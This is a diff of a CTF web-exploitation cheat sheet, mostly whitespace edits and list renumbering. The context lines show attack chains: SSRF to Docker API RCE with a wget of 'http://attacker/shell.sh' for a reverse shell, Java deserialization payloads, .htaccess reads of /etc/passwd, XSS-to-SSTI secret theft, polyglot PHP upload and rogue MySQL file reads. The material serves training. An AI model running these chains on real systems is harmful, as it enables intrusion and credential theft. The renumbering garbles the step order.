@@ -1,6 +1,7 @@
 # CTF Web - Advanced Server-Side Techniques (Part 2)
 
 ## Table of Contents
+
 - [SSRF to Docker API RCE Chain (H7CTF 2025)](#ssrf-to-docker-api-rce-chain-h7ctf-2025)
 - [Castor XML Deserialization via xsi:type Polymorphism (Atlas HTB)](#castor-xml-deserialization-via-xsitype-polymorphism-atlas-htb)
 - [Apache ErrorDocument Expression File Read (Zero HTB)](#apache-errordocument-expression-file-read-zero-htb)
@@ -27,6 +28,7 @@ See also: [server-side-advanced.md](server-side-advanced.md) for Part 1 (ExifToo
 **Pattern (Moby Dock):** Web app with SSRF vulnerability exposes unauthenticated Docker daemon API on port 2375. Chain SSRF through an internal proxy endpoint to relay POST requests and achieve RCE.
 
 **Step 1 — Discover internal services via SSRF:**
+
 ```bash
 # Enumerate localhost ports through SSRF
 curl "http://target/validate?url=http://localhost:2375/version"
@@ -34,6 +36,7 @@ curl "http://target/validate?url=http://localhost:8090/docs"
 ```
 
 **Step 2 — Extract files from running containers via Docker archive endpoint:**
+
 ```bash
 # List containers
 curl "http://target/validate?url=http://localhost:2375/containers/json"
@@ -60,6 +63,7 @@ curl "http://target/validate?url=http://localhost:8090/request?method=post\
 ```
 
 **For reverse shell access:**
+
 ```bash
 # 1. Download shell script into container
 # Cmd: ["wget", "http://attacker/shell.sh", "-O", "/tmp/shell.sh"]
@@ -69,8 +73,9 @@ curl "http://target/validate?url=http://localhost:8090/request?method=post\
 ```
 
 **Key Docker API endpoints for exploitation:**
+
 | Endpoint | Method | Purpose |
-|----------|--------|---------|
+| ---------- | -------- | --------- |
 | `/version` | GET | Confirm Docker API access |
 | `/containers/json` | GET | List running containers |
 | `/containers/<id>/archive?path=<path>` | GET | Extract files (tar format) |
@@ -92,6 +97,7 @@ curl "http://target/validate?url=http://localhost:8090/request?method=post\
 **Requires:** Java 11 (not 17+) — ysoserial gadgets fail on Java 17+ due to module access restrictions.
 
 **XML payload example with Spring beans for RMI callback:**
+
 ```xml
 <data xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
       xmlns:java="http://java.sun.com">
@@ -124,12 +130,15 @@ java -cp ysoserial.jar ysoserial.exploit.JRMPListener 1099 CommonsBeanutils1 'ba
 **Requires:** `AllowOverride FileInfo` in userdir config.
 
 **Attack chain:**
+
 1. Upload `.htaccess` to subdirectory via SFTP (Secure File Transfer Protocol):
+
 ```apache
 ErrorDocument 404 "%{file:/etc/passwd}"
 ```
-2. Request a nonexistent URL in that directory to trigger the 404 handler
-3. Read PHP source via `cat -v` to see raw content:
+1. Request a nonexistent URL in that directory to trigger the 404 handler
+2. Read PHP source via `cat -v` to see raw content:
+
 ```apache
 ErrorDocument 404 "%{file:/var/www/html/stats.php}"
 ```
@@ -145,6 +154,7 @@ ErrorDocument 404 "%{file:/var/www/html/stats.php}"
 **Pattern:** PHP code blocks a specific input value via string equality check, then interpolates the input into a filesystem path. Path normalization bypasses the string check while resolving to the blocked resource.
 
 **Vulnerable code:**
+
 ```php
 if ($_POST['name'] == "GM") die("you can not view&save with 'GM'");
 $db = sqlite_open("/var/game_db/gamesim_" . $_SESSION['scrap'] . ".db");
@@ -300,10 +310,12 @@ def inject_payload(image_key, payload_hex):
     })
 ```
 
-4. Include the embedded PHP file via zip:// wrapper:
+1. Include the embedded PHP file via zip:// wrapper:
+
 ```text
 http://target/?op=zip://uploads/HASH.png%23s
 ```
+
 This unzips `HASH.png` (which is also a valid ZIP) and includes `s.php` from inside it.
 
 **Key insight:** ZIP files store their central directory at the end, so any file format can have a valid ZIP appended (or embedded) without breaking the original format. The `zip://` PHP wrapper ignores file extensions and extracts by content. PNG palette data provides controllable consecutive bytes ideal for embedding small ZIP payloads. This bypasses: (a) file extension restrictions (.php → .png), (b) image validation (file remains a valid PNG), (c) metadata stripping (palette data is structural, not metadata).
@@ -315,6 +327,7 @@ This unzips `HASH.png` (which is also a valid ZIP) and includes `s.php` from ins
 **Pattern (SBBS):** Flask app renders 404 error messages using `render_template_string()` with the request URL interpolated. Error pages only appear for localhost requests. Chain XSS → localhost fetch → SSTI in error page.
 
 1. Flask error handler directly interpolates URL into template:
+
 ```python
 @app.errorhandler(404)
 def not_found(e=None):
@@ -322,9 +335,10 @@ def not_found(e=None):
     return render_template_string(template % message), 404
 ```
 
-2. Error pages only render for 127.0.0.1 (external IPs get nginx 404)
+1. Error pages only render for 127.0.0.1 (external IPs get nginx 404)
 
-3. XSS payload triggers localhost request with SSTI in the URL:
+2. XSS payload triggers localhost request with SSTI in the URL:
+
 ```javascript
 <script>
 function hack(url, callback){
@@ -340,7 +354,7 @@ hack("/{{ config.from_object('admin.app') }}{{ config.FLAG }}")
 </script>
 ```
 
-4. `config.from_object('module.path')` loads application config including secrets
+1. `config.from_object('module.path')` loads application config including secrets
 
 **Key insight:** Flask's template globals don't directly expose the `app` object, but `config.from_object()` can load arbitrary Python modules into the config dict, making their attributes accessible via `{{ config.KEY }}`. The XSS-to-SSTI chain bypasses two restrictions: (a) SSTI only works on localhost error pages, (b) template globals lack direct app access. Look for `render_template_string()` with user-controlled input in error handlers.
 
@@ -473,6 +487,7 @@ curl 'http://localhost:9200/_search' -d '{
 ```
 
 **Via SSRF (URL-encoded for GET parameter):**
+
 ```python
 import requests
 import urllib.parse
@@ -496,6 +511,7 @@ print(r.text)
 **Pattern:** When a service connects to your controlled MySQL server with `LOAD DATA LOCAL` enabled, send a rogue response requesting arbitrary file reads from the client machine. The MySQL protocol allows the server to request the client to send any local file during the `LOAD DATA LOCAL INFILE` handshake, regardless of what query the client intended to execute.
 
 **How it works:**
+
 1. Victim application connects to attacker-controlled MySQL server (e.g., via SSRF or misconfigured DB host)
 2. Attacker server completes the handshake normally
 3. When the client sends any query, the rogue server responds with a file transfer request packet
@@ -547,6 +563,7 @@ conn.close()
 ```
 
 **Useful files to request:**
+
 ```text
 /etc/passwd                    # User enumeration
 /etc/shadow                    # Password hashes (if client runs as root)
